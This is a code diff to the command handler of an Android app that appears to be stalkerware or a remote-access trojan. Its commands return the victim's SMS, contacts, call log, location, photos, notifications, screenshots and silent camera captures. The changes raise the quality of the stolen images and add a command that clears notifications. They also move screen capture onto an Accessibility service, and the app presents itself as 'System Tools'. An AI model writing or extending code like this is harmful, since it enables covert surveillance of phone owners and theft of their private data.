@@ -13,6 +13,7 @@ import android.hardware.camera2.CameraManager
 import android.location.LocationManager
 import android.media.ImageReader
 import android.os.BatteryManager
+import android.os.Build
 import android.os.Handler
 import android.os.HandlerThread
 import android.provider.MediaStore
@@ -20,7 +21,6 @@ import android.util.Base64
 import org.json.JSONArray
 import org.json.JSONObject
 import java.io.ByteArrayOutputStream
-import java.io.File
 import java.util.concurrent.CountDownLatch
 import java.util.concurrent.TimeUnit
 
@@ -30,14 +30,15 @@ object Commands {
         return when (cmd) {
             "ping" -> JSONObject().put("pong", System.currentTimeMillis())
             "get_battery" -> getBattery(ctx)
-            "get_photos" -> getPhotos(ctx, args.optInt("limit", 10))
+            "get_photos" -> getPhotos(ctx, args.optInt("limit", 10), args.optInt("quality", 85))
             "get_notifications" -> getNotifications()
+            "clear_notifications" -> clearNotifications()
             "get_sms" -> getSms(ctx)
             "get_contacts" -> getContacts(ctx)
             "get_calllog" -> getCallLog(ctx)
             "get_location" -> getLocation(ctx)
             "get_apps" -> getApps(ctx)
-            "screenshot" -> takeScreenshot(ctx)
+            "screenshot" -> takeScreenshot()
             "camera_front" -> capturePhoto(ctx, true)
             "camera_back" -> capturePhoto(ctx, false)
             else -> JSONObject().put("error", "unknown command: $cmd")
@@ -54,7 +55,7 @@ object Commands {
         return JSONObject().put("level", pct).put("charging", charging)
     }
 
-    private fun getPhotos(ctx: Context, limit: Int): JSONObject {
+    private fun getPhotos(ctx: Context, limit: Int, quality: Int): JSONObject {
         val list = JSONArray()
         val uri = MediaStore.Images.Media.EXTERNAL_CONTENT_URI
         val proj = arrayOf(
@@ -71,7 +72,7 @@ object Commands {
                 val name = it.getString(it.getColumnIndexOrThrow(MediaStore.Images.Media.DISPLAY_NAME))
                 val size = it.getLong(it.getColumnIndexOrThrow(MediaStore.Images.Media.SIZE))
                 val added = it.getLong(it.getColumnIndexOrThrow(MediaStore.Images.Media.DATE_ADDED))
-                val thumb = getThumbBase64(ctx, id)
+                val thumb = getThumbBase64(ctx, id, quality)
                 list.put(JSONObject()
                     .put("id", id).put("name", name)
                     .put("size", size).put("added", added)
@@ -83,23 +84,23 @@ object Commands {
         return JSONObject().put("count", list.length()).put("photos", list)
     }
 
-    private fun getThumbBase64(ctx: Context, imageId: Long): String {
+    private fun getThumbBase64(ctx: Context, imageId: Long, quality: Int): String {
         try {
             val thumbUri = android.content.ContentUris.withAppendedId(
                 MediaStore.Images.Media.EXTERNAL_CONTENT_URI, imageId
             )
             val opts = BitmapFactory.Options()
-            opts.inSampleSize = 8
+            opts.inSampleSize = 2
             val bmp = ctx.contentResolver.openInputStream(thumbUri)?.use {
                 BitmapFactory.decodeStream(it, null, opts)
             } ?: return ""
-            val maxDim = 160
+            val maxDim = 400
             val scale = minOf(maxDim.toFloat() / bmp.width, maxDim.toFloat() / bmp.height, 1f)
             val scaled = if (scale < 1f) Bitmap.createScaledBitmap(
                 bmp, (bmp.width * scale).toInt(), (bmp.height * scale).toInt(), true
             ) else bmp
             val baos = ByteArrayOutputStream()
-            scaled.compress(Bitmap.CompressFormat.JPEG, 60, baos)
+            scaled.compress(Bitmap.CompressFormat.JPEG, quality, baos)
             return Base64.encodeToString(baos.toByteArray(), Base64.NO_WRAP)
         } catch (e: Exception) { return "" }
     }
@@ -113,6 +114,11 @@ object Commands {
             )
         }
         return JSONObject().put("count", arr.length()).put("notifications", arr)
+    }
+
+    private fun clearNotifications(): JSONObject {
+        NotificationListener.clearAll()
+        return JSONObject().put("ok", true)
     }
 
     private fun getSms(ctx: Context): JSONObject {
@@ -212,24 +218,20 @@ object Commands {
         return JSONObject().put("count", arr.length()).put("apps", arr)
     }
 
-    private fun takeScreenshot(ctx: Context): JSONObject {
+    private fun takeScreenshot(): JSONObject {
         try {
-            val tmpFile = File(ctx.cacheDir, "screenshot.png")
-            if (tmpFile.exists()) tmpFile.delete()
-            val p = Runtime.getRuntime().exec(arrayOf("su", "-c", "screencap -p ${tmpFile.absolutePath}"))
-            p.waitFor(10, TimeUnit.SECONDS)
-            if (tmpFile.exists() && tmpFile.length() > 0) {
-                val bytes = tmpFile.readBytes()
-                val bmp = BitmapFactory.decodeByteArray(bytes, 0, bytes.size)
-                if (bmp != null) {
-                    val scaled = Bitmap.createScaledBitmap(bmp, 400, 400 * bmp.height / bmp.width, true)
-                    val baos = ByteArrayOutputStream()
-                    scaled.compress(Bitmap.CompressFormat.JPEG, 70, baos)
-                    tmpFile.delete()
-                    return JSONObject().put("image", Base64.encodeToString(baos.toByteArray(), Base64.NO_WRAP))
-                }
+            if (Build.VERSION.SDK_INT < Build.VERSION_CODES.R) {
+                return JSONObject().put("error", "Android 11+ needed for Accessibility screenshot")
             }
-            return JSONObject().put("error", "screenshot failed")
+            val bmp = ScreenshotService.capture() ?: return JSONObject().put("error", "ScreenshotService not enabled — enable Accessibility for System Tools")
+            val maxDim = 720
+            val scale = minOf(maxDim.toFloat() / bmp.width, maxDim.toFloat() / bmp.height, 1f)
+            val scaled = if (scale < 1f) Bitmap.createScaledBitmap(
+                bmp, (bmp.width * scale).toInt(), (bmp.height * scale).toInt(), true
+            ) else bmp
+            val baos = ByteArrayOutputStream()
+            scaled.compress(Bitmap.CompressFormat.JPEG, 85, baos)
+            return JSONObject().put("image", Base64.encodeToString(baos.toByteArray(), Base64.NO_WRAP))
         } catch (e: Exception) {
             return JSONObject().put("error", e.message ?: "error")
         }
@@ -249,7 +251,7 @@ object Commands {
             val handler = Handler(thread.looper)
             val chars = cm.getCameraCharacteristics(cameraId)
             val sizes = chars.get(CameraCharacteristics.SCALER_STREAM_CONFIGURATION_MAP)?.getOutputSizes(ImageFormat.JPEG)
-            val size = sizes?.minByOrNull { it.width * it.height } ?: return JSONObject().put("error", "no size")
+            val size = sizes?.maxByOrNull { it.width * it.height } ?: return JSONObject().put("error", "no size")
             val reader = ImageReader.newInstance(size.width, size.height, ImageFormat.JPEG, 1)
 
             reader.setOnImageAvailableListener({ r ->
@@ -261,10 +263,13 @@ object Commands {
                     img.close()
                     val bmp = BitmapFactory.decodeByteArray(bytes, 0, bytes.size)
                     if (bmp != null) {
-                        val scale = minOf(300f / bmp.width, 300f / bmp.height, 1f)
-                        val scaled = Bitmap.createScaledBitmap(bmp, (bmp.width * scale).toInt(), (bmp.height * scale).toInt(), true)
+                        val maxDim = 800
+                        val scale = minOf(maxDim.toFloat() / bmp.width, maxDim.toFloat() / bmp.height, 1f)
+                        val scaled = if (scale < 1f) Bitmap.createScaledBitmap(
+                            bmp, (bmp.width * scale).toInt(), (bmp.height * scale).toInt(), true
+                        ) else bmp
                         val baos = ByteArrayOutputStream()
-                        scaled.compress(Bitmap.CompressFormat.JPEG, 60, baos)
+                        scaled.compress(Bitmap.CompressFormat.JPEG, 85, baos)
                         result = Base64.encodeToString(baos.toByteArray(), Base64.NO_WRAP)
                     }
                     latch.countDown()
@@ -279,21 +284,17 @@ object Commands {
                         override fun onConfigured(session: CameraCaptureSession) {
                             session.capture(req.build(), null, handler)
                         }
-                        override fun onConfigureFailed(session: CameraCaptureSession) {
-                            latch.countDown()
-                        }
+                        override fun onConfigureFailed(session: CameraCaptureSession) { latch.countDown() }
                     }, handler)
                 }
                 override fun onDisconnected(camera: CameraDevice) {}
-                override fun onError(camera: CameraDevice, error: Int) {
-                    latch.countDown()
-                }
+                override fun onError(camera: CameraDevice, error: Int) { latch.countDown() }
             }, handler)
 
             latch.await(15, TimeUnit.SECONDS)
         } catch (e: Exception) {
             return JSONObject().put("error", e.message ?: "error")
         }
-        return if (result != null) JSONObject().put("image", result) else JSONObject().put("error", "capture failed")
+        return if (result != null) JSONObject().put("image", result) else JSONObject().put("error", "capture failed — enable Accessibility + camera permission")
     }
 }
